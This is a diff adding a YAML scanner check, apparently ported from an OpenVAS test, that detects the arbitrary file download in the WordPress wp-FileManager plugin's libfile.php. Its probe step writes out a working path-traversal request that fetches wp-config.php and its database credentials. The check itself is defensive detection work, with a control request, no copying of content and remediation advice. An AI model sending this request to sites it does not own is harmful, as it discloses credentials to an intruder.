@@ -1,0 +1,92 @@
+# WordPress wp-FileManager plugin < 1.4.0 — arbitrary file download in libfile.php (no CVE)
+#
+# wp-content/plugins/wp-filemanager/incl/libfile.php?path=<dir>&filename=<name>&action=download streams any file the
+# web server can read, so path=../../ with filename=wp-config.php returns the WordPress configuration.
+#
+# Detection (QoD 75, category file-read): the download request for wp-config.php under /wordpress, /blog or the web
+# root must answer HTTP 200 with the DB_NAME, DB_USER and DB_PASSWORD definitions. Control: the same request for an
+# absent file must not carry them. Only a boolean is kept: the file content never reaches the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_wordpress_wp_filemanager_file_dwnld_vuln.nasl (GPL-2.0-only).
+# Improvement: absent-file control, and the configuration content is not copied into the evidence.
+uid: a4067ea3-a699-45b9-8a66-a6691e9e09d6
+name: "WordPress wp-FileManager libfile.php arbitrary file download"
+description: |
+  The libfile.php script of the wp-FileManager plugin for WordPress (before 1.4.0) serves the file named in the
+  filename parameter from the directory named in the path parameter, with no restriction to the plugin's own
+  folder, so a request for wp-config.php discloses the database credentials.
+
+  The test requests wp-config.php through the download action with path=../../ and reports the server when the reply
+  carries the DB_NAME, DB_USER and DB_PASSWORD definitions. A request for a file that does not exist must not carry
+  them. The configuration content is never copied into the finding.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, wp-filemanager, file-read, plugin]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ m: "noctis-absent-" + rand_hex(6) }
+    store_as: g
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/wordpress", "/blog", ""]
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {status: 0, body: ""}
+
+  - id: probe
+    action: http_request
+    method: GET
+    path: "{{dir}}/wp-content/plugins/wp-filemanager/incl/libfile.php?&path=../../&filename=wp-config.php&action=download"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: p
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{dir}}/wp-content/plugins/wp-filemanager/incl/libfile.php?&path=../../&filename={{g.m}}.php&action=download"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'p.status == 200 && type_of(p.body) == "string" && p.body.contains("DB_NAME") && p.body.contains("DB_USER") && p.body.contains("DB_PASSWORD")'
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let has = |b| type_of(b) == "string" && b.contains("DB_NAME") && b.contains("DB_USER") && b.contains("DB_PASSWORD");
+      #{ hit: p.status == 200 && has.call(p.body) && c.status != 0 && !has.call(c.body) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "WordPress wp-FileManager arbitrary file download"
+        description: "libfile.php returned wp-config.php through the download action, while a request for an absent file did not return configuration definitions."
+        remediation: "Update the wp-FileManager plugin to 1.4.0 or later, or remove it."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/wp-content/plugins/wp-filemanager/incl/libfile.php?path=../../&filename=wp-config.php&action=download returned the DB_NAME, DB_USER and DB_PASSWORD definitions"
+      stop: true
